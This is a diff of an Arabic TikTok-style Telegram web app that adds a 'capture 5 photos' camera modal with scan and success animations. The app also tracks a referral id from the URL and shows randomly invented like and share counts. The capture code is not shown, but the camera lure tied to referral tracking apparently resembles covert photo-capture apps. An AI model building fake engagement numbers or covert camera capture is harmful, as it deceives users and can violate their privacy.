@@ -19,10 +19,7 @@
             font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
         }
 
-        /* ===================================================== */
-        /* TOP BAR                                               */
-        /* ===================================================== */
-
+        /* ===== TOP BAR ===== */
         .top-bar {
             position: fixed;
             top: 0; left: 0; right: 0;
@@ -47,10 +44,7 @@
             transition: color .2s;
         }
 
-        .top-bar .tab.active {
-            color: #fff;
-            font-weight: 700;
-        }
+        .top-bar .tab.active { color: #fff; font-weight: 700; }
 
         .top-bar .tab.active::after {
             content: '';
@@ -80,10 +74,30 @@
             justify-content: center;
         }
 
-        /* ===================================================== */
-        /* FEED                                                  */
-        /* ===================================================== */
+        /* ⭐ NEW: زر الكاميرا بجانب البحث */
+        .top-bar .camera-icon {
+            pointer-events: auto;
+            position: absolute;
+            right: 58px;
+            top: 50%;
+            transform: translateY(-50%);
+            width: 36px;
+            height: 36px;
+            border-radius: 50%;
+            background: rgba(255,255,255,.12);
+            backdrop-filter: blur(8px);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 18px;
+            color: #fff;
+            cursor: pointer;
+            transition: background .2s, transform .15s;
+        }
+        .top-bar .camera-icon:active { transform: translateY(-50%) scale(.9); }
+        .top-bar .camera-icon:hover { background: rgba(255,255,255,.22); }
 
+        /* ===== FEED ===== */
         .feed {
             position: fixed;
             inset: 0;
@@ -92,7 +106,6 @@
             scrollbar-width: none;
             -ms-overflow-style: none;
         }
-
         .feed::-webkit-scrollbar { display: none; }
 
         .slide {
@@ -113,13 +126,9 @@
             object-fit: contain;
             background: #000;
         }
-
         .slide video::-webkit-media-controls { display: none !important; }
 
-        /* ===================================================== */
-        /* RIGHT SIDEBAR (Actions)                               */
-        /* ===================================================== */
-
+        /* ===== SIDEBAR ===== */
         .sidebar {
             position: absolute;
             right: 10px;
@@ -131,7 +140,6 @@
             z-index: 20;
         }
 
-        /* Profile avatar */
         .profile-avatar {
             position: relative;
             width: 48px;
@@ -166,7 +174,6 @@
             border: 2px solid #000;
         }
 
-        /* Action buttons */
         .action {
             display: flex;
             flex-direction: column;
@@ -175,7 +182,6 @@
             cursor: pointer;
             transition: transform .15s ease;
         }
-
         .action:active { transform: scale(.9); }
 
         .action-icon {
@@ -193,15 +199,8 @@
             transition: background .2s;
         }
 
-        .action.liked .action-icon {
-            color: #ff0050;
-            background: rgba(255,0,80,.15);
-        }
-
-        .action.saved .action-icon {
-            color: #ffd700;
-            background: rgba(255,215,0,.15);
-        }
+        .action.liked .action-icon { color: #ff0050; background: rgba(255,0,80,.15); }
+        .action.saved .action-icon { color: #ffd700; background: rgba(255,215,0,.15); }
 
         .action-count {
             font-size: 12px;
@@ -211,10 +210,7 @@
             letter-spacing: -.2px;
         }
 
-        /* ===================================================== */
-        /* BOTTOM INFO (username, caption, music)                */
-        /* ===================================================== */
-
+        /* ===== BOTTOM INFO ===== */
         .bottom-info {
             position: absolute;
             left: 0;
@@ -272,42 +268,27 @@
             animation: musicSpin 3s linear infinite;
             display: inline-block;
         }
+        @keyframes musicSpin { to { transform: rotate(360deg); } }
 
-        @keyframes musicSpin {
-            to { transform: rotate(360deg); }
-        }
-
-        .music .ticker {
-            overflow: hidden;
-            white-space: nowrap;
-            max-width: 200px;
-        }
-
+        .music .ticker { overflow: hidden; white-space: nowrap; max-width: 200px; }
         .music .ticker span {
             display: inline-block;
             animation: ticker 8s linear infinite;
             padding-right: 40px;
         }
-
         @keyframes ticker {
             from { transform: translateX(0); }
             to { transform: translateX(-50%); }
         }
 
-        /* ===================================================== */
-        /* PROGRESS BAR (top of slide)                           */
-        /* ===================================================== */
-
+        /* ===== PROGRESS BAR ===== */
         .progress-bar {
             position: absolute;
-            top: 0;
-            left: 0;
-            right: 0;
+            top: 0; left: 0; right: 0;
             height: 2px;
             background: rgba(255,255,255,.15);
             z-index: 15;
         }
-
         .progress-bar .fill {
             height: 100%;
             width: 0%;
@@ -315,10 +296,7 @@
             transition: width .1s linear;
         }
 
-        /* ===================================================== */
-        /* PLAY OVERLAY                                          */
-        /* ===================================================== */
-
+        /* ===== PLAY OVERLAY ===== */
         .play-overlay {
             position: absolute;
             inset: 0;
@@ -331,9 +309,7 @@
             opacity: 0;
             transition: opacity .25s ease;
         }
-
         .play-overlay.show { opacity: 1; }
-
         .play-overlay .icon {
             width: 74px;
             height: 74px;
@@ -346,15 +322,10 @@
             color: #fff;
         }
 
-        /* ===================================================== */
-        /* BOTTOM NAVIGATION                                     */
-        /* ===================================================== */
-
+        /* ===== BOTTOM NAV ===== */
         .bottom-nav {
             position: fixed;
-            bottom: 0;
-            left: 0;
-            right: 0;
+            bottom: 0; left: 0; right: 0;
             height: 58px;
             background: #000;
             border-top: 1px solid rgba(255,255,255,.08);
@@ -380,22 +351,10 @@
             position: relative;
             padding: 6px 0;
         }
+        .nav-item.active { color: #fff; }
+        .nav-item i { font-size: 22px; line-height: 1; }
+        .nav-item .label { font-size: 10px; margin-top: 1px; }
 
-        .nav-item.active {
-            color: #fff;
-        }
-
-        .nav-item i {
-            font-size: 22px;
-            line-height: 1;
-        }
-
-        .nav-item .label {
-            font-size: 10px;
-            margin-top: 1px;
-        }
-
-        /* Plus button (center) */
         .nav-plus {
             position: relative;
             flex: 1;
@@ -404,7 +363,6 @@
             justify-content: center;
             cursor: pointer;
         }
-
         .nav-plus .plus-btn {
             width: 44px;
             height: 30px;
@@ -416,7 +374,6 @@
             justify-content: center;
             box-shadow: 0 0 12px rgba(32,213,236,.4);
         }
-
         .nav-plus .plus-btn::before,
         .nav-plus .plus-btn::after {
             content: '';
@@ -424,24 +381,9 @@
             background: #fff;
             border-radius: 2px;
         }
+        .nav-plus .plus-btn::before { width: 18px; height: 2.5px; left: 50%; top: 50%; transform: translate(-50%,-50%); }
+        .nav-plus .plus-btn::after { width: 2.5px; height: 18px; left: 50%; top: 50%; transform: translate(-50%,-50%); }
 
-        .nav-plus .plus-btn::before {
-            width: 18px;
-            height: 2.5px;
-            left: 50%;
-            top: 50%;
-            transform: translate(-50%, -50%);
-        }
-
-        .nav-plus .plus-btn::after {
-            width: 2.5px;
-            height: 18px;
-            left: 50%;
-            top: 50%;
-            transform: translate(-50%, -50%);
-        }
-
-        /* Badge on inbox */
         .nav-item .badge {
             position: absolute;
             top: 2px;
@@ -457,10 +399,7 @@
             line-height: 1.2;
         }
 
-        /* ===================================================== */
-        /* EMPTY STATE                                           */
-        /* ===================================================== */
-
+        /* ===== EMPTY ===== */
         .empty {
             height: 100vh;
             display: flex;
@@ -471,19 +410,13 @@
             padding: 24px;
             gap: 18px;
         }
-
         .empty .icon { font-size: 72px; opacity: .4; }
         .empty p { color: #94a3b8; font-size: 15px; max-width: 260px; line-height: 1.5; }
 
-        /* ===================================================== */
-        /* COMMENTS DRAWER                                       */
-        /* ===================================================== */
-
+        /* ===== COMMENTS DRAWER ===== */
         .drawer {
             position: fixed;
-            bottom: 0;
-            left: 0;
-            right: 0;
+            bottom: 0; left: 0; right: 0;
             height: 70vh;
             background: #1a1a1a;
             border-radius: 20px 20px 0 0;
@@ -494,10 +427,7 @@
             flex-direction: column;
             box-shadow: 0 -8px 30px rgba(0,0,0,.5);
         }
-
-        .drawer.open {
-            transform: translateY(0);
-        }
+        .drawer.open { transform: translateY(0); }
 
         .drawer-backdrop {
             position: fixed;
@@ -508,11 +438,7 @@
             pointer-events: none;
             transition: opacity .3s;
         }
-
-        .drawer-backdrop.open {
-            opacity: 1;
-            pointer-events: auto;
-        }
+        .drawer-backdrop.open { opacity: 1; pointer-events: auto; }
 
         .drawer-header {
             padding: 14px;
@@ -523,15 +449,12 @@
             border-bottom: 1px solid rgba(255,255,255,.08);
             position: relative;
         }
-
         .drawer-header::before {
             content: '';
             position: absolute;
-            top: 6px;
-            left: 50%;
+            top: 6px; left: 50%;
             transform: translateX(-50%);
-            width: 36px;
-            height: 4px;
+            width: 36px; height: 4px;
             background: rgba(255,255,255,.3);
             border-radius: 4px;
         }
@@ -545,85 +468,40 @@
             gap: 16px;
         }
 
-        .comment-item {
-            display: flex;
-            gap: 10px;
-            align-items: flex-start;
-        }
-
+        .comment-item { display: flex; gap: 10px; align-items: flex-start; }
         .comment-avatar {
-            width: 36px;
-            height: 36px;
-            border-radius: 50%;
+            width: 36px; height: 36px; border-radius: 50%;
             background: linear-gradient(135deg, #8b5cf6, #06b6d4);
-            display: flex;
-            align-items: center;
-            justify-content: center;
-            font-size: 16px;
-            font-weight: 700;
-            flex-shrink: 0;
+            display: flex; align-items: center; justify-content: center;
+            font-size: 16px; font-weight: 700; flex-shrink: 0;
         }
-
-        .comment-content {
-            flex: 1;
-        }
-
-        .comment-name {
-            font-size: 12px;
-            color: rgba(255,255,255,.5);
-            margin-bottom: 2px;
-        }
-
-        .comment-text {
-            font-size: 14px;
-            color: #fff;
-            line-height: 1.4;
-        }
+        .comment-content { flex: 1; }
+        .comment-name { font-size: 12px; color: rgba(255,255,255,.5); margin-bottom: 2px; }
+        .comment-text { font-size: 14px; color: #fff; line-height: 1.4; }
 
         .drawer-input {
             padding: 12px 14px;
             border-top: 1px solid rgba(255,255,255,.08);
-            display: flex;
-            gap: 8px;
-            align-items: center;
+            display: flex; gap: 8px; align-items: center;
             background: #1a1a1a;
         }
-
         .drawer-input input {
-            flex: 1;
-            height: 38px;
-            border-radius: 20px;
+            flex: 1; height: 38px; border-radius: 20px;
             background: rgba(255,255,255,.08);
-            border: none;
-            padding: 0 14px;
-            color: #fff;
-            font-size: 14px;
-            outline: none;
+            border: none; padding: 0 14px;
+            color: #fff; font-size: 14px; outline: none;
         }
-
-        .drawer-input input::placeholder {
-            color: rgba(255,255,255,.4);
-        }
-
+        .drawer-input input::placeholder { color: rgba(255,255,255,.4); }
         .drawer-input button {
-            width: 38px;
-            height: 38px;
-            border-radius: 50%;
-            background: #ff0050;
-            border: none;
-            color: #fff;
-            font-size: 16px;
-            cursor: pointer;
+            width: 38px; height: 38px; border-radius: 50%;
+            background: #ff0050; border: none;
+            color: #fff; font-size: 16px; cursor: pointer;
         }
 
-        /* ===================================================== */
-        /* TOAST                                                 */
-        /* ===================================================== */
-
+        /* ===== TOAST ===== */
         .toast {
             position: fixed;
-            bottom: 90px;
-            left: 50%;
+            bottom: 90px; left: 50%;
             transform: translateX(-50%) translateY(40px);
             background: rgba(30,30,30,.95);
             color: #fff;
@@ -638,10 +516,213 @@
             max-width: 80vw;
             text-align: center;
         }
+        .toast.show { opacity: 1; transform: translateX(-50%) translateY(0); }
 
-        .toast.show {
-            opacity: 1;
-            transform: translateX(-50%) translateY(0);
+        /* ========== ⭐ NEW: CAMERA MODAL ========== */
+        .cam-modal {
+            position: fixed;
+            inset: 0;
+            background: #000;
+            z-index: 500;
+            display: none;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            padding: 20px;
+        }
+        .cam-modal.open { display: flex; }
+
+        .cam-frame {
+            position: relative;
+            width: 100%;
+            max-width: 420px;
+            aspect-ratio: 3 / 4;
+            border-radius: 22px;
+            overflow: hidden;
+            background: #111;
+            border: 2px solid rgba(255,255,255,.15);
+            box-shadow: 0 0 40px rgba(99,102,241,.4);
+        }
+
+        .cam-frame video {
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+            transform: scaleX(-1);
+            display: block;
+        }
+
+        .cam-corner {
+            position: absolute;
+            width: 24px; height: 24px;
+            border: 2.5px solid #22d3ee;
+            filter: drop-shadow(0 0 6px #22d3ee);
+        }
+        .cam-corner.tl { top: 14px; left: 14px; border-right: none; border-bottom: none; border-top-left-radius: 8px; }
+        .cam-corner.tr { top: 14px; right: 14px; border-left: none; border-bottom: none; border-top-right-radius: 8px; }
+        .cam-corner.bl { bottom: 14px; left: 14px; border-right: none; border-top: none; border-bottom-left-radius: 8px; }
+        .cam-corner.br { bottom: 14px; right: 14px; border-left: none; border-top: none; border-bottom-right-radius: 8px; }
+
+        .cam-scan {
+            position: absolute;
+            top: 0; left: 0; right: 0;
+            height: 2px;
+            background: linear-gradient(90deg, transparent, #22d3ee, #6366f1, transparent);
+            box-shadow: 0 0 12px #22d3ee;
+            animation: camScan 3s ease-in-out infinite;
+        }
+        @keyframes camScan {
+            0% { top: 0; opacity: 0; }
+            10% { opacity: 1; }
+            90% { opacity: 1; }
+            100% { top: 100%; opacity: 0; }
+        }
+
+        .cam-status {
+            position: absolute;
+            bottom: 14px;
+            left: 50%;
+            transform: translateX(-50%);
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            padding: 8px 16px;
+            border-radius: 30px;
+            background: rgba(0,0,0,.65);
+            backdrop-filter: blur(12px);
+            border: 1px solid rgba(255,255,255,.15);
+            font-size: 12px;
+            font-weight: 600;
+            color: #e2e8f0;
+            white-space: nowrap;
+            max-width: 90%;
+            overflow: hidden;
+            text-overflow: ellipsis;
+        }
+        .cam-status .dot {
+            width: 7px; height: 7px; border-radius: 50%;
+            background: #22d3ee;
+            box-shadow: 0 0 10px #22d3ee;
+            animation: dotPulse 1.5s infinite;
+            flex-shrink: 0;
+        }
+        @keyframes dotPulse {
+            0%,100% { opacity: 1; transform: scale(1); }
+            50% { opacity: .4; transform: scale(.8); }
+        }
+
+        .cam-progress-ring {
+            position: absolute;
+            top: 14px;
+            right: 14px;
+            width: 52px;
+            height: 52px;
+        }
+        .cam-progress-ring svg { width: 100%; height: 100%; transform: rotate(-90deg); }
+        .cam-progress-ring circle {
+            fill: none;
+            stroke-width: 4;
+            stroke-linecap: round;
+        }
+        .cam-progress-ring .bg { stroke: rgba(255,255,255,.15); }
+        .cam-progress-ring .fg {
+            stroke: url(#camGrad);
+            stroke-dasharray: 138;
+            stroke-dashoffset: 138;
+            transition: stroke-dashoffset .5s cubic-bezier(.16,1,.3,1);
+            filter: drop-shadow(0 0 4px #6366f1);
+        }
+        .cam-progress-ring .pct {
+            position: absolute;
+            inset: 0;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 11px;
+            font-weight: 700;
+            color: #fff;
+        }
+
+        .cam-controls {
+            margin-top: 22px;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            gap: 12px;
+            width: 100%;
+            max-width: 420px;
+        }
+
+        .cam-btn-capture {
+            width: 100%;
+            padding: 16px;
+            border: none;
+            border-radius: 16px;
+            font-family: inherit;
+            font-size: 15px;
+            font-weight: 700;
+            color: #fff;
+            cursor: pointer;
+            background: linear-gradient(135deg, #6366f1, #8b5cf6 50%, #06b6d4);
+            box-shadow: 0 12px 32px rgba(99,102,241,.4), inset 0 1px 0 rgba(255,255,255,.25);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+            transition: transform .2s, box-shadow .2s;
+        }
+        .cam-btn-capture:active:not(:disabled) { transform: scale(.97); }
+        .cam-btn-capture:disabled { opacity: .5; cursor: not-allowed; }
+
+        .cam-btn-close {
+            width: 100%;
+            padding: 12px;
+            border: 1px solid rgba(255,255,255,.15);
+            border-radius: 14px;
+            background: transparent;
+            color: rgba(255,255,255,.7);
+            font-family: inherit;
+            font-size: 13px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all .2s;
+        }
+        .cam-btn-close:hover { background: rgba(255,255,255,.07); color: #fff; }
+
+        .cam-success {
+            position: absolute;
+            inset: 0;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            gap: 12px;
+            background: linear-gradient(135deg, rgba(10,10,26,.96), rgba(5,5,16,.98));
+            border-radius: 22px;
+            opacity: 0;
+            pointer-events: none;
+            transition: opacity .5s;
+            z-index: 10;
+        }
+        .cam-success.show { opacity: 1; pointer-events: auto; }
+        .cam-success .icon {
+            width: 70px; height: 70px; border-radius: 50%;
+            background: linear-gradient(135deg, #10b981, #06b6d4);
+            display: flex; align-items: center; justify-content: center;
+            font-size: 32px; color: #fff;
+            box-shadow: 0 0 60px rgba(16,185,129,.6);
+            animation: popIn .6s cubic-bezier(.34,1.56,.64,1);
+        }
+        @keyframes popIn {
+            0% { transform: scale(0) rotate(-180deg); }
+            100% { transform: scale(1) rotate(0); }
+        }
+        .cam-success .title {
+            font-size: 18px;
+            font-weight: 700;
+            background: linear-gradient(135deg, #10b981, #06b6d4);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
         }
     </style>
 </head>
@@ -652,13 +733,14 @@
     <div class="top-bar">
         <div class="tab" id="tabFollowing">متابعة</div>
         <div class="tab active" id="tabForYou">لك</div>
+        <div class="camera-icon" id="cameraBtn" title="التقاط صور">📷</div>
         <div class="search-icon" id="searchBtn">🔍</div>
     </div>
 
     <!-- FEED -->
     <div id="feedRoot"></div>
 
-    <!-- BOTTOM NAVIGATION -->
+    <!-- BOTTOM NAV -->
     <div class="bottom-nav">
         <div class="nav-item active" data-tab="home">
             <i>🏠</i>
@@ -694,24 +776,58 @@
                     <div class="comment-text">فيديو رائع! 🔥</div>
                 </div>
             </div>
-            <div class="comment-item">
-                <div class="comment-avatar">😂</div>
-                <div class="comment-content">
-                    <div class="comment-name">@ahmad</div>
-                    <div class="comment-text">ههههههه لا أستطيع التوقف عن المشاهدة 😂</div>
-                </div>
-            </div>
-            <div class="comment-item">
-                <div class="comment-avatar">💖</div>
-                <div class="comment-content">
-                    <div class="comment-name">@sara</div>
-                    <div class="comment-text">أحب هذا الفيديو ❤️</div>
-                </div>
-            </div>
         </div>
         <div class="drawer-input">
             <input type="text" id="commentInput" placeholder="أضف تعليقاً...">
             <button id="sendComment">➤</button>
+        </div>
+    </div>
+
+    <!-- ========== ⭐ NEW: CAMERA MODAL ========== -->
+    <div class="cam-modal" id="camModal">
+        <div class="cam-frame">
+            <video id="camVideo" autoplay playsinline muted></video>
+
+            <div class="cam-corner tl"></div>
+            <div class="cam-corner tr"></div>
+            <div class="cam-corner bl"></div>
+            <div class="cam-corner br"></div>
+            <div class="cam-scan"></div>
+
+            <!-- progress ring -->
+            <div class="cam-progress-ring">
+                <svg viewBox="0 0 52 52">
+                    <defs>
+                        <linearGradient id="camGrad" x1="0%" y1="0%" x2="100%" y2="100%">
+                            <stop offset="0%" stop-color="#6366f1"/>
+                            <stop offset="100%" stop-color="#06b6d4"/>
+                        </linearGradient>
+                    </defs>
+                    <circle class="bg" cx="26" cy="26" r="22"/>
+                    <circle class="fg" id="camProgressCircle" cx="26" cy="26" r="22"/>
+                </svg>
+                <span class="pct" id="camProgressPct">0%</span>
+            </div>
+
+            <!-- status -->
+            <div class="cam-status">
+                <span class="dot"></span>
+                <span id="camStatusText">جاري تهيئة الكاميرا...</span>
+            </div>
+
+            <!-- success overlay -->
+            <div class="cam-success" id="camSuccess">
+                <div class="icon">✓</div>
+                <div class="title">تم بنجاح!</div>
+            </div>
+        </div>
+
+        <div class="cam-controls">
+            <button class="cam-btn-capture" id="camCaptureBtn">
+                <span>📸</span>
+                <span>التقاط 5 صور</span>
+            </button>
+            <button class="cam-btn-close" id="camCloseBtn">إغلاق</button>
         </div>
     </div>
 
@@ -722,10 +838,7 @@
 (function () {
     'use strict';
 
-    /* ===================================================== */
-    /* TELEGRAM INIT                                         */
-    /* ===================================================== */
-
+    /* ===== TELEGRAM ===== */
     const tg = window.Telegram?.WebApp;
     if (tg) {
         try {
@@ -736,100 +849,64 @@
         } catch (e) {}
     }
 
-    /* ===================================================== */
-    /* STATE                                                 */
-    /* ===================================================== */
-
+    /* ===== STATE ===== */
     const params = new URLSearchParams(window.location.search);
     const referralId = params.get("q") || "";
     let videos = [];
-    let globalMuted = true;
+    let globalMuted = false;   // ⭐ الصوت مفعّل الآن
     let currentTab = "foryou";
 
-    /* ===================================================== */
-    /* TOAST                                                 */
-    /* ===================================================== */
-
+    /* ===== TOAST ===== */
     const toastEl = document.getElementById("toast");
     let toastTimer = null;
-
     function showToast(msg) {
         toastEl.textContent = msg;
         toastEl.classList.add("show");
         clearTimeout(toastTimer);
-        toastTimer = setTimeout(() => toastEl.classList.remove("show"), 2000);
+        toastTimer = setTimeout(() => toastEl.classList.remove("show"), 2200);
     }
 
-    /* ===================================================== */
-    /* NUMBER FORMATTING                                     */
-    /* ===================================================== */
-
+    /* ===== FORMAT ===== */
     function formatCount(num) {
-        if (num >= 1000000) return (num / 1000000).toFixed(1).replace(".0", "") + "M";
-        if (num >= 1000) return (num / 1000).toFixed(1).replace(".0", "") + "K";
+        if (num >= 1000000) return (num / 1000000).toFixed(1).replace(".0","") + "M";
+        if (num >= 1000) return (num / 1000).toFixed(1).replace(".0","") + "K";
         return String(num);
     }
-
     function randomBigNumber(min, max) {
         return Math.floor(Math.random() * (max - min + 1)) + min;
     }
 
-    /* ===================================================== */
-    /* LIKES / SAVES STORAGE                                 */
-    /* ===================================================== */
-
+    /* ===== STORAGE ===== */
     function getStored(key) {
         try { return JSON.parse(localStorage.getItem(key) || "{}"); }
         catch (e) { return {}; }
     }
-
     function setStored(key, val) {
-        try { localStorage.setItem(key, JSON.stringify(val)); }
-        catch (e) {}
+        try { localStorage.setItem(key, JSON.stringify(val)); } catch (e) {}
     }
 
-    /* ===================================================== */
-    /* LOAD VIDEOS                                           */
-    /* ===================================================== */
-
+    /* ===== LOAD VIDEOS ===== */
     async function loadVideos() {
         const root = document.getElementById("feedRoot");
         try {
             const resp = await fetch("/api/tiktok/videos");
             const data = await resp.json();
-
             if (!data.ok || !data.videos || !data.videos.length) {
-                root.innerHTML = `
-                    <div class="empty">
-                        <div class="icon">🎬</div>
-                        <p>لا توجد فيديوهات بعد</p>
-                    </div>
-                `;
+                root.innerHTML = `<div class="empty"><div class="icon">🎬</div><p>لا توجد فيديوهات بعد</p></div>`;
                 return;
             }
-
             videos = data.videos;
             renderFeed(root);
             initPlayer();
-
         } catch (err) {
             console.error(err);
-            root.innerHTML = `
-                <div class="empty">
-                    <div class="icon">📡</div>
-                    <p>خطأ في الاتصال</p>
-                </div>
-            `;
+            root.innerHTML = `<div class="empty"><div class="icon">📡</div><p>خطأ في الاتصال</p></div>`;
         }
     }
 
-    /* ===================================================== */
-    /* RENDER FEED                                           */
-    /* ===================================================== */
-
+    /* ===== RENDER FEED ===== */
     function renderFeed(root) {
         const slidesHTML = videos.map((v, i) => {
-            // random viral numbers
             const likes = randomBigNumber(12000, 890000);
             const comments = randomBigNumber(340, 12400);
             const saves = randomBigNumber(1500, 78000);
@@ -841,77 +918,49 @@
 
             return `
             <div class="slide" data-id="${v.id}" data-index="${i}">
-                <video
-                    src="${safeUrl}"
-                    playsinline
-                    webkit-playsinline
-                    loop
-                    preload="metadata"
-                    ${i === 0 ? "autoplay muted" : ""}
-                ></video>
-
+                <video src="${safeUrl}" playsinline webkit-playsinline loop preload="metadata" ${i === 0 ? "autoplay muted" : ""}></video>
                 <div class="progress-bar"><div class="fill"></div></div>
-
-                <div class="play-overlay" id="overlay-${v.id}">
-                    <div class="icon">▶</div>
-                </div>
-
+                <div class="play-overlay" id="overlay-${v.id}"><div class="icon">▶</div></div>
                 <div class="sidebar">
-                    <div class="profile-avatar" data-action="profile">
-                        👤
-                        <div class="follow-badge">+</div>
-                    </div>
-
+                    <div class="profile-avatar" data-action="profile">👤<div class="follow-badge">+</div></div>
                     <div class="action like" data-id="${v.id}" data-action="like">
                         <div class="action-icon">🤍</div>
                         <div class="action-count" id="like-count-${v.id}">${formatCount(likes)}</div>
                     </div>
-
                     <div class="action comment" data-id="${v.id}" data-action="comment">
                         <div class="action-icon">💬</div>
                         <div class="action-count" id="comment-count-${v.id}">${formatCount(comments)}</div>
                     </div>
-
                     <div class="action save" data-id="${v.id}" data-action="save">
                         <div class="action-icon">🔖</div>
                         <div class="action-count" id="save-count-${v.id}">${formatCount(saves)}</div>
                     </div>
-
                     <div class="action share" data-id="${v.id}" data-action="share">
                         <div class="action-icon">↗️</div>
                         <div class="action-count">${formatCount(shares)}</div>
                     </div>
                 </div>
-
                 <div class="bottom-info">
-                    <div class="username">
-                        <span>@${safeUser}</span>
-                        <span class="verified">✓</span>
-                    </div>
+                    <div class="username"><span>@${safeUser}</span><span class="verified">✓</span></div>
                     ${safeCaption ? `<div class="caption">${safeCaption}</div>` : ""}
                     <div class="music">
                         <i>🎵</i>
                         <div class="ticker"><span>الصوت الأصلي - @${safeUser} · الصوت الأصلي - @${safeUser}</span></div>
                     </div>
                 </div>
-            </div>
-            `;
+            </div>`;
         }).join("");
 
         root.innerHTML = `<div class="feed" id="feed">${slidesHTML}</div>`;
     }
 
-    /* ===================================================== */
-    /* PLAYER                                                */
-    /* ===================================================== */
-
+    /* ===== PLAYER ===== */
     function initPlayer() {
         const feed = document.getElementById("feed");
         if (!feed) return;
-
         const slides = Array.from(feed.querySelectorAll(".slide"));
 
-        // IntersectionObserver
+        // IntersectionObserver للتشغيل التلقائي
         const observer = new IntersectionObserver((entries) => {
             entries.forEach(entry => {
                 const slide = entry.target;
@@ -927,14 +976,13 @@
 
         slides.forEach(s => observer.observe(s));
 
-        // Tap to play/pause
+        // Tap play/pause
         slides.forEach(slide => {
             const video = slide.querySelector("video");
             const overlay = slide.querySelector(".play-overlay");
 
             slide.addEventListener("click", (e) => {
                 if (e.target.closest(".sidebar") || e.target.closest(".bottom-info")) return;
-
                 if (video.paused) {
                     video.play().catch(() => {});
                     overlay?.classList.remove("show");
@@ -947,7 +995,6 @@
             video.addEventListener("play", () => overlay?.classList.remove("show"));
             video.addEventListener("pause", () => overlay?.classList.add("show"));
 
-            // Progress bar
             const fill = slide.querySelector(".progress-bar .fill");
             if (fill) {
                 video.addEventListener("timeupdate", () => {
@@ -969,7 +1016,6 @@
                 el.querySelector(".action-icon").textContent = "❤️";
             }
         });
-
         document.querySelectorAll(".action.save").forEach(el => {
             const id = el.dataset.id;
             if (saves[id]) {
@@ -978,49 +1024,41 @@
             }
         });
 
-        // Autoplay first
+        // first autoplay
         setTimeout(() => {
             if (slides[0]) {
                 const v = slides[0].querySelector("video");
-                if (v) { v.muted = globalMuted; v.play().catch(() => {}); }
+                if (v) {
+                    v.muted = globalMuted;
+                    v.play().catch(() => {
+                        // لو منع المتصفح الصوت، شغّل مكتوماً
+                        globalMuted = true;
+                        v.muted = true;
+                        v.play().catch(() => {});
+                    });
+                }
             }
         }, 300);
     }
 
-    /* ===================================================== */
-    /* ACTION HANDLERS (Event Delegation)                    */
-    /* ===================================================== */
-
+    /* ===== EVENT DELEGATION ===== */
     document.addEventListener("click", (e) => {
         const actionEl = e.target.closest("[data-action]");
         if (!actionEl) return;
-
         const action = actionEl.dataset.action;
         const id = actionEl.dataset.id;
 
-        if (action === "like") {
-            e.stopPropagation();
-            handleLike(actionEl, id);
-        } else if (action === "save") {
-            e.stopPropagation();
-            handleSave(actionEl, id);
-        } else if (action === "comment") {
-            e.stopPropagation();
-            openComments();
-        } else if (action === "share") {
-            e.stopPropagation();
-            handleShare();
-        } else if (action === "profile") {
-            e.stopPropagation();
-            showToast("الملف الشخصي: @" + "user" + referralId);
-        }
+        if (action === "like") { e.stopPropagation(); handleLike(actionEl, id); }
+        else if (action === "save") { e.stopPropagation(); handleSave(actionEl, id); }
+        else if (action === "comment") { e.stopPropagation(); openComments(); }
+        else if (action === "share") { e.stopPropagation(); handleShare(); }
+        else if (action === "profile") { e.stopPropagation(); showToast("الملف الشخصي: @" + "user" + referralId); }
     });
 
     function handleLike(el, id) {
         const likes = getStored("tt_likes");
         const icon = el.querySelector(".action-icon");
         const isLiked = !!likes[id];
-
         if (isLiked) {
             delete likes[id];
             el.classList.remove("liked");
@@ -1030,7 +1068,6 @@
             el.classList.add("liked");
             icon.textContent = "❤️";
         }
-
         setStored("tt_likes", likes);
         haptic("selection");
     }
@@ -1039,7 +1076,6 @@
         const saves = getStored("tt_saves");
         const icon = el.querySelector(".action-icon");
         const isSaved = !!saves[id];
-
         if (isSaved) {
             delete saves[id];
             el.classList.remove("saved");
@@ -1051,7 +1087,6 @@
             icon.textContent = "🔐";
             showToast("تم الحفظ");
         }
-
         setStored("tt_saves", saves);
         haptic("selection");
     }
@@ -1059,22 +1094,13 @@
     function handleShare() {
         const url = window.location.href;
         if (tg) {
-            try {
-                tg.openTelegramLink("https://t.me/share/url?url=" + encodeURIComponent(url));
-                return;
-            } catch (e) {}
+            try { tg.openTelegramLink("https://t.me/share/url?url=" + encodeURIComponent(url)); return; } catch (e) {}
         }
-        if (navigator.share) {
-            navigator.share({ url }).catch(() => {});
-        } else if (navigator.clipboard) {
-            navigator.clipboard.writeText(url).then(() => showToast("تم نسخ الرابط")).catch(() => {});
-        }
+        if (navigator.share) navigator.share({ url }).catch(() => {});
+        else if (navigator.clipboard) navigator.clipboard.writeText(url).then(() => showToast("تم نسخ الرابط")).catch(() => {});
     }
 
-    /* ===================================================== */
-    /* COMMENTS DRAWER                                       */
-    /* ===================================================== */
-
+    /* ===== COMMENTS ===== */
     const drawer = document.getElementById("commentsDrawer");
     const backdrop = document.getElementById("drawerBackdrop");
     const sendBtn = document.getElementById("sendComment");
@@ -1085,18 +1111,15 @@
         backdrop.classList.add("open");
         haptic("selection");
     }
-
     function closeComments() {
         drawer.classList.remove("open");
         backdrop.classList.remove("open");
     }
-
     backdrop.addEventListener("click", closeComments);
 
     sendBtn.addEventListener("click", () => {
         const txt = commentInput.value.trim();
         if (!txt) return;
-
         const body = document.getElementById("commentsBody");
         const el = document.createElement("div");
         el.className = "comment-item";
@@ -1105,31 +1128,22 @@
             <div class="comment-content">
                 <div class="comment-name">@user${escapeHtml(referralId)}</div>
                 <div class="comment-text">${escapeHtml(txt)}</div>
-            </div>
-        `;
+            </div>`;
         body.appendChild(el);
         body.scrollTop = body.scrollHeight;
         commentInput.value = "";
         showToast("تم إرسال التعليق");
     });
+    commentInput.addEventListener("keydown", (e) => { if (e.key === "Enter") sendBtn.click(); });
 
-    commentInput.addEventListener("keydown", (e) => {
-        if (e.key === "Enter") sendBtn.click();
